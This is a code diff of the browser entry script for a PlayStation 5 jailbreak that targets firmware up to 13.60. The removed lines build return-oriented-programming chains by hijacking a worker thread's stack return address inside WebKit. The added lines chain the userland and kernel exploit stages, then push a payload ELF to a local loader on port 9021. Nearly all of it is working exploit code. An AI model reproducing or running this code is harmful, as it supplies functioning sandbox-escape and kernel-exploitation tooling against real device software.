@@ -1,262 +1,102 @@
-function countFingerprints(p, stack, expected) {
-  let count = 0;
-  for (let offset = 0x7f000; offset < 0x80000; offset += 0x8) {
-    const v = p.read8(stack.add32(offset));
-    if (v.low === expected.low && v.hi === expected.hi) count++;
+// PS5 <= 13.60 jailbreak entry for qwrt-ps5-jailbreak.
+// Engine: ufm42/wobkot (MIT, see ../../LICENSE.wobkot) — userland (webkit) + kernel (kexp + elfldr).
+// Router integration: firmware gate, console logging and the QWRT autoload handoff after elfldr is up.
+
+const logger = {
+  verbose: true,
+
+  init() {
+    this.console = document.getElementById('console');
+  },
+  info(msg) {
+    this.log('[+]', `${msg}`);
+  },
+  error(msg) {
+    this.log('[-]', `${msg}`);
+  },
+  debug(msg) {
+    if (this.verbose) this.log('[*]', `${msg}`);
+  },
+  log(prefix, msg) {
+    if (!this.console) return;
+
+    this.console.append(`${prefix} ${String(msg).replace(/\n/g, `\n${prefix} `)}\n`);
+    this.console.scrollTop = this.console.scrollHeight;
+  },
+};
+
+window.onerror = function (message, source, line, column, error) {
+  let msg = message;
+
+  if (error && error.stack) {
+    msg += `\n${error.stack}`;
+  } else {
+    msg += `\n@${source}:${line}:${column}`;
   }
-  return count;
+
+  logger.error(msg);
+  return true;
+};
+
+window.onunhandledrejection = function (event) {
+  const err = event.reason;
+
+  let msg = err && err.message ? err.message : String(err);
+
+  if (err && err.stack) {
+    msg += `\n${err.stack}`;
+  }
+
+  logger.error(msg);
+};
+
+function load_script(src) {
+  return new Promise((resolve, reject) => {
+    const script = document.createElement('script');
+    script.src = src;
+    script.onload = resolve;
+    script.onerror = () => {
+      reject(new Error(`Failed to load script: ${src}`));
+    };
+    document.head.appendChild(script);
+  });
 }
 
-async function findWorkerStack(p, libKernelBase) {
-  const PTHREAD_NEXT_THREAD_OFFSET = 0x38;
-  const PTHREAD_STACK_ADDR_OFFSET = 0xa8;
-  const PTHREAD_STACK_SIZE_OFFSET = 0xb0;
+async function load_file(src) {
+  const res = await fetch(src);
 
-  const plausible = (a) =>
-    a.hi >= 0 && a.hi < 0x8000 && a.low >= 0x10000 && (a.low & 0x7) === 0;
-
-  const head = libKernelBase.add32(OFFSET_lk__thread_list);
-
-  // Collect every plausibility-gated 0x80000 stack.
-  const stacks = [];
-  let steps = 0;
-  for (
-    let thread = p.read8(head);
-    thread.low != 0x0 && thread.hi != 0x0 && steps++ < 512;
-  ) {
-    if (!plausible(thread)) break;
-
-    const next = p.read8(thread.add32(PTHREAD_NEXT_THREAD_OFFSET));
-    const stack = p.read8(thread.add32(PTHREAD_STACK_ADDR_OFFSET));
-    const stacksz = p.read8(thread.add32(PTHREAD_STACK_SIZE_OFFSET));
-    if (stacksz.hi === 0 && stacksz.low === 0x80000 && plausible(stack))
-      stacks.push(stack);
-    thread = next;
+  if (!res.ok) {
+    throw new Error(`HTTP ${res.status}: ${src}`);
   }
-  if (stacks.length === 0)
-    throw new Error(`failed to find worker. (libkernel thread_list @ 0x${head.toString()}; scanned ${steps} thread nodes)`);
 
-  // fingerprint-select. The rop_slave thread parks in the libkernel
-  const expected = libKernelBase.add32(OFFSET_lk_worker_wait_return);
-  for (let attempt = 0; attempt < 50; attempt++) {
-    const hits = stacks.filter((stack) =>
-      countFingerprints(p, stack, expected) > 0,
-    );
-    if (hits.length === 1) return hits[0];
-    if (hits.length === 0) {
-      await new Promise((resolve) => setTimeout(resolve, 1));
-      continue;
-    }
-    throw new Error(`worker-stack signature ambiguous: ${hits.length}/${stacks.length} plausible 0x80000 stacks are parked at kbase+${(OFFSET_lk_worker_wait_return >>> 0).toString(16)}`);
-  }
-  throw new Error(`no plausible 0x80000 stack parked at kbase+${(OFFSET_lk_worker_wait_return >>> 0).toString(16)} after retries (${stacks.length} candidates scanned)`);
+  const buf = await res.arrayBuffer();
+  return new Uint8Array(buf);
 }
 
-async function findWorkerReturnSlot(p, stack, libKernelBase) {
-  const expected = libKernelBase.add32(OFFSET_lk_worker_wait_return);
-  let lastCount = 0;
-
-  for (let attempt = 0; attempt < 50; attempt++) {
-    let hit = null;
-    let count = 0;
-    for (let offset = 0x7f000; offset < 0x80000; offset += 0x8) {
-      const candidate = stack.add32(offset);
-      const value = p.read8(candidate);
-      if (value.low !== expected.low || value.hi !== expected.hi) continue;
-
-      hit = candidate;
-      count++;
-    }
-    if (count === 1) {
-      return hit;
-    }
-    lastCount = count;
-    await new Promise((resolve) => setTimeout(resolve, 1));
-  }
-  throw new Error(`worker wait return fingerprint count ${lastCount}, expected 1`);
+// Old-style logger shim used by the router handoff helper below.
+function log(message, type = 'log') {
+  if (type === 'error') logger.error(message);
+  else logger.info(message);
 }
 
-function log(message, type = "log") {
-  window.writeLog(message, type);
-}
+window.writeLog = log;
 
-const ROP_WAIT_MS = 20000;
+const RELAPSE_SUPPORTED_MAJORS = [7, 8, 9, 10, 11, 12, 13];
 
-function jbmark(tag, detail) {
-  try {
-    if (window.jb && typeof window.jb.mark === "function")
-      window.jb.mark(tag, String(detail));
-  } catch (e) {}
-}
+function firmware_gate() {
+  const ua = navigator.userAgent;
+  if (!ua.includes('PlayStation 5')) throw new Error('PlayStation 5 Required');
 
-async function prepareRop(p) {
-  const ctor = globalThis.__ps5NativeCtor;
-  let webkitBase;
-  if (typeof ctor === "number" && typeof OFFSET_wk_host_constructor_candidates !== "undefined") {
-    for (const offset of OFFSET_wk_host_constructor_candidates) {
-      const candidate = ctor - offset;
-      if (candidate >= 0x800000000 && candidate < 0x900000000 && candidate % 0x4000 === 0) {
-        webkitBase = candidate;
-        break;
-      }
-    }
-  }
-  if (webkitBase === undefined)
-    throw new Error("no host-constructor candidate gave a valid base (ctor=0x" + String(ctor) + ")");
-  const libSceNKWebKitBase = new int64(webkitBase % 0x100000000,
-    Math.floor(webkitBase / 0x100000000));
+  const match = /PlayStation 5\/(\d+)\.(\d+)/.exec(ua);
+  if (!match) throw new Error('FW version not found');
 
-  let libSceLibcInternalBase = p.read8(
-    libSceNKWebKitBase.add32(OFFSET_wk_memset_import),
-  );
-  libSceLibcInternalBase.sub32inplace(OFFSET_lc_memset);
-
-  let libKernelBase = p.read8(
-    libSceNKWebKitBase.add32(OFFSET_wk___stack_chk_guard_import),
-  );
-  libKernelBase.sub32inplace(OFFSET_lk___stack_chk_guard);
-
-  const gadgets = {};
-  const syscalls = {};
-
-  for (const gadget in wk_gadgetmap) {
-    gadgets[gadget] = libSceNKWebKitBase.add32(wk_gadgetmap[gadget]);
-  }
-  for (const sysc in syscall_map) {
-    syscalls[sysc] = libKernelBase.add32(syscall_map[sysc]);
+  const major = Number.parseInt(match[1], 10);
+  const minor = Number.parseInt(match[2], 16);
+  if (!RELAPSE_SUPPORTED_MAJORS.includes(major) || (major === 13 && minor > 0x60)) {
+    throw new Error(`FW ${match[1]}.${match[2]} is not supported by the <= 13.60 Relapse engine (use ElNino on 14.xx)`);
   }
 
-  const allocations = [];
-
-  function malloc(size, type = 4) {
-    const backing =
-      type === 1
-        ? new Uint8Array(1000 + size)
-        : new Uint32Array(0x10000 + size);
-    allocations.push(backing);
-
-    const ptr = p.read8(p.leakval(backing).add32(0x10));
-    ptr.backing = backing;
-    return ptr;
-  }
-
-  function stringify(str) {
-    const bufView = new Uint8Array(str.length + 1);
-    for (let i = 0; i < str.length; i++) {
-      bufView[i] = str.charCodeAt(i) & 0xff;
-    }
-
-    const ptr = p.read8(p.leakval(bufView).add32(0x10));
-    ptr.backing = bufView;
-    return ptr;
-  }
-
-  function writestr(addr, str) {
-    let waddr = addr.add32(0);
-    if (typeof str == "string") {
-      for (let i = 0; i < str.length; i++) {
-        let byte = str.charCodeAt(i);
-        if (byte == 0) {
-          break;
-        }
-        p.write1(waddr, byte);
-        waddr.add32inplace(0x1);
-      }
-    }
-    p.write1(waddr, 0x0);
-  }
-
-  const worker = new Worker("./src/utils/rop_slave.js");
-
-  async function waitForWorker() {
-    return new Promise((resolve, reject) => {
-      worker.onmessage = () => resolve();
-      worker.onerror = () => reject(new Error("Worker failed to load"));
-      worker.postMessage(0);
-    });
-  }
-
-  jbmark("Worker", "waiting");
-  await waitForWorker();
-  jbmark("Worker", "ready");
-
-  const workerStack = await findWorkerStack(p, libKernelBase);
-  const originalContext = malloc(0x40);
-
-  const returnAddress = await findWorkerReturnSlot(p, workerStack, libKernelBase);
-  const originalReturnAddress = p.read8(returnAddress);
-  const stackPointerSlot = returnAddress.add32(0x8);
-
-  function prepareChain(chain) {
-    chain.push(gadgets["pop rdi"]);
-    chain.push(originalContext);
-    chain.push(libSceLibcInternalBase.add32(OFFSET_lc_setjmp));
-  }
-
-  async function launchChain(chain) {
-    const originalStackPointer = p.read8(stackPointerSlot);
-    chain.push_write8(originalContext, originalReturnAddress);
-    chain.push_write8(originalContext.add32(0x10), returnAddress);
-    chain.push_write8(stackPointerSlot, originalStackPointer);
-    chain.push(gadgets["pop rdi"]);
-    chain.push(originalContext);
-    chain.push(libSceLibcInternalBase.add32(OFFSET_lc_longjmp));
-
-    p.write8(returnAddress, gadgets["pop rsp"]);
-    p.write8(stackPointerSlot, chain.stack_entry_point);
-
-    const completed = await new Promise((resolve) => {
-      let settled = false;
-      const finish = (value) => {
-        if (settled) return;
-        settled = true;
-        resolve(value);
-      };
-      worker.onmessage = () => finish(true);
-      setTimeout(() => finish(false), ROP_WAIT_MS);
-      worker.postMessage(0);
-    });
-
-    if (!completed)
-      throw new Error(`the rop worker never answered in ${ROP_WAIT_MS / 1000}s - refusing to continue on a chain that never ran. (Reload.)`);
-  }
-
-  const runtime = {
-    write8: p.write8,
-    write4: p.write4,
-    write2: p.write2,
-    write1: p.write1,
-    read8: p.read8,
-    read4: p.read4,
-    read2: p.read2,
-    read1: p.read1,
-    leakval: p.leakval,
-    pre_chain: prepareChain,
-    launch_chain: launchChain,
-    malloc,
-    stringify,
-    writestr,
-    libSceLibcInternalBase,
-    libKernelBase,
-    syscalls,
-    gadgets,
-  };
-
-  const chain = new worker_rop(runtime);
-
-  const JB_POISON = new int64(0xdeadbeef, 0x00c0ffee);
-  p.write8(chain.return_value, JB_POISON);
-  const pid = await chain.syscall(SYS_GETPID);
-  if (pid.low == JB_POISON.low && pid.hi == JB_POISON.hi) {
-    throw new Error("Worker chain did not execute; the return slot is unchanged.");
-  }
-
-  if (pid.low == 0) {
-    throw new Error("WebKit exploit failed.");
-  }
-  jbmark("Worker chain", "ready");
-
-  return { p: runtime, chain };
+  return `${match[1]}.${match[2]}`;
 }
 
 async function probePayloadManager(timeoutMs = 900) {
@@ -270,9 +110,9 @@ async function probePayloadManager(timeoutMs = 900) {
     };
     const timer = setTimeout(() => finish(false), timeoutMs);
     try {
-      fetch("http://127.0.0.1:8084/favicon.svg?_=" + Date.now(), {
-        mode: "no-cors",
-        cache: "no-store",
+      fetch('http://127.0.0.1:8084/favicon.svg?_=' + Date.now(), {
+        mode: 'no-cors',
+        cache: 'no-store',
       })
         .then(() => finish(true))
         .catch(() => finish(false));
@@ -282,85 +122,104 @@ async function probePayloadManager(timeoutMs = 900) {
   });
 }
 
-async function main(userlandRW) {
-  const { p, chain } = await prepareRop(userlandRW);
-  const { runKernelExploit } = await import("./relapse_exploit.js");
-  const result = await runKernelExploit(p, chain, log);
-  if (!result || !result.done)
-    throw new Error("kernel exploit did not finish");
+async function router_handoff() {
+  log('kernel exploit complete', 'info');
+  log('elfldr is listening on port 9021', 'info');
 
-  if (result.payloads) {
-    log("kernel exploit complete", "info");
-    log("elfldr is listening on port 9021", "info");
-    try {
-      const params = new URLSearchParams(window.location.search || "");
-      if (params.get("noautoload") === "1" || params.get("nopld") === "1") {
-        log("autoload skipped (?noautoload=1)", "info");
+  try {
+    const params = new URLSearchParams(window.location.search || '');
+    if (params.get('noautoload') === '1' || params.get('nopld') === '1') {
+      log('autoload skipped (?noautoload=1)', 'info');
+      return;
+    }
+    if (params.get('forceautoload') !== '1') {
+      const alreadyUp = await probePayloadManager(900);
+      if (alreadyUp) {
+        log('Payload Manager (:8084) already running - skipping autoload to prevent duplicate launch (?forceautoload=1 to override)', 'info');
         return;
       }
-      if (params.get("forceautoload") !== "1") {
-        const alreadyUp = await probePayloadManager(900);
-        if (alreadyUp) {
-          log("Payload Manager (:8084) already running - skipping autoload to prevent duplicate launch (?forceautoload=1 to override)", "info");
-          return;
-        }
-      }
-      const delayRaw = params.get("autoloaddelay") || params.get("plddelay") || "";
-      const delayMatch = /^(\d+)$/.exec(delayRaw);
-
-      if (!params.get("autoload")) {
-        const routerCfg = await new Promise((resolve) => {
-          let done = false;
-          const finish = (v) => {
-            if (done) return;
-            done = true;
-            clearTimeout(timer);
-            resolve(v);
-          };
-          const timer = setTimeout(() => finish(null), 1500);
-          try {
-            fetch("/payloads/list?_=" + Date.now(), { cache: "no-store" })
-              .then((r) => (r.ok ? r.json() : null))
-              .then((d) => finish(d))
-              .catch(() => finish(null));
-          } catch (e) {
-            finish(null);
-          }
-        });
-        if (routerCfg && routerCfg.mode === "router_dir") {
-          const list = Array.isArray(routerCfg.payloads) ? routerCfg.payloads : [];
-          const navDelay = delayMatch ? Math.max(0, Math.min(60000, Number(delayMatch[1]))) : 2000;
-          const injectTarget = list.length > 0 ? (routerCfg.inject_url || "/inject.html#auto") : "/inject.html";
-          log(`Router Autoload mode active (${list.length} payload(s)); opening ${injectTarget} in ${(navDelay / 1000).toFixed(1)}s`, "info");
-          setTimeout(() => {
-            try {
-              window.location.href = injectTarget;
-            } catch (e) {}
-          }, navDelay);
-          return;
-        }
-      }
-
-      const delay = delayMatch ? Math.max(0, Math.min(60000, Number(delayMatch[1]))) : 2500;
-      const defaultUrl = new URL("/relapse/payloads/pldmgr.elf", window.location.origin).href;
-      const payloadUrl = params.get("autoload") || defaultUrl;
-      const dest = "http://127.0.0.1:9021/?uri=" + encodeURIComponent(payloadUrl);
-      log(`loading Payload Manager in ${(delay / 1000).toFixed(1)}s: ${payloadUrl}`, "info");
-      try { fetch("/pldmgr/ensure-zh?wait=1&_=" + Date.now(), { cache: "no-store" }).catch(() => {}); } catch (e) {}
-      setTimeout(() => {
-        try {
-          window.location.href = dest;
-        } catch (e) {}
-      }, delay);
-    } catch (e) {
-      log(`autoload handoff error: ${(e && e.message) || e}`, "warn");
     }
-  } else {
-    log("kernel chain complete: root and sandbox escape are active", "info");
+    const delayRaw = params.get('autoloaddelay') || params.get('plddelay') || '';
+    const delayMatch = /^(\d+)$/.exec(delayRaw);
+
+    if (!params.get('autoload')) {
+      const routerCfg = await new Promise((resolve) => {
+        let done = false;
+        const finish = (v) => {
+          if (done) return;
+          done = true;
+          clearTimeout(timer);
+          resolve(v);
+        };
+        const timer = setTimeout(() => finish(null), 1500);
+        try {
+          fetch('/payloads/list?_=' + Date.now(), { cache: 'no-store' })
+            .then((r) => (r.ok ? r.json() : null))
+            .then((d) => finish(d))
+            .catch(() => finish(null));
+        } catch (e) {
+          finish(null);
+        }
+      });
+      if (routerCfg && routerCfg.mode === 'router_dir') {
+        const list = Array.isArray(routerCfg.payloads) ? routerCfg.payloads : [];
+        const navDelay = delayMatch ? Math.max(0, Math.min(60000, Number(delayMatch[1]))) : 2000;
+        const injectTarget = list.length > 0 ? (routerCfg.inject_url || '/inject.html#auto') : '/inject.html';
+        log(`Router Autoload mode active (${list.length} payload(s)); opening ${injectTarget} in ${(navDelay / 1000).toFixed(1)}s`, 'info');
+        setTimeout(() => {
+          try {
+            window.location.href = injectTarget;
+          } catch (e) {}
+        }, navDelay);
+        return;
+      }
+    }
+
+    const delay = delayMatch ? Math.max(0, Math.min(60000, Number(delayMatch[1]))) : 2500;
+    const defaultUrl = new URL('/relapse/payloads/pldmgr.elf', window.location.origin).href;
+    const payloadUrl = params.get('autoload') || defaultUrl;
+    const dest = 'http://127.0.0.1:9021/?uri=' + encodeURIComponent(payloadUrl);
+    log(`loading Payload Manager in ${(delay / 1000).toFixed(1)}s: ${payloadUrl}`, 'info');
+    try {
+      fetch('/pldmgr/ensure-zh?wait=1&_=' + Date.now(), { cache: 'no-store' }).catch(() => {});
+    } catch (e) {}
+    setTimeout(() => {
+      try {
+        window.location.href = dest;
+      } catch (e) {}
+    }, delay);
+  } catch (e) {
+    log(`autoload handoff error: ${(e && e.message) || e}`, 'warn');
   }
 }
 
-const fwScript = document.createElement("script");
-document.body.appendChild(fwScript);
+async function main() {
+  logger.init();
+  logger.info('Credits: Sonic_Iso, Jordy, ntfargo, ufm42, Dr. Yenyen, TheFlow, SlidyBat, Flatz, cow, nhk, bollarz, Sleirsgoevy, EchoStretch, EarthOnion');
+  logger.info(`Agent: ${navigator.userAgent}`);
+  logger.info(`Firmware: ${firmware_gate()}`);
 
-fwScript.setAttribute("src", `offsets/${window.fw_str}.js?v=` + Date.now());
+  await load_script('src/misc.js');
+
+  version.init();
+
+  switch (version.console) {
+    case 5:
+      await load_script('src/ps5/impl.js');
+      break;
+    default:
+      throw new Error(`Unsupported console ${version.console}`);
+  }
+
+  await load_script('src/userland.js');
+  await userland_main();
+
+  await load_script('src/kernel.js');
+  await kernel_main();
+
+  await router_handoff();
+}
+
+main().catch((error) => {
+  logger.error(error && error.stack ? error.stack : String(error));
+});
